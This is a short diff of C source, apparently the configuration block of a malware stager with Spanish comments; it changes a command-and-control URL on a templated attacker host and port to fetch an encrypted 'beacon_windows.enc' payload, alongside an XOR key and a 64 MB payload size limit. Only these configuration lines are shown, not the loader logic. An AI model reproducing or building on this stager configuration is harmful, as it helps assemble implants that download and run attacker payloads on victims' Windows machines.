@@ -7,7 +7,7 @@
 #pragma comment(lib, "crypt32.lib")
 
 // === CONFIGURACIÓN ===
-#define C2_URL "http://{lhost}:{lport}/s/beacon.enc"
+#define C2_URL "http://{lhost}:{lport}/s/beacon_windows.enc"
 #define XOR_KEY 0x33
 #define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
 
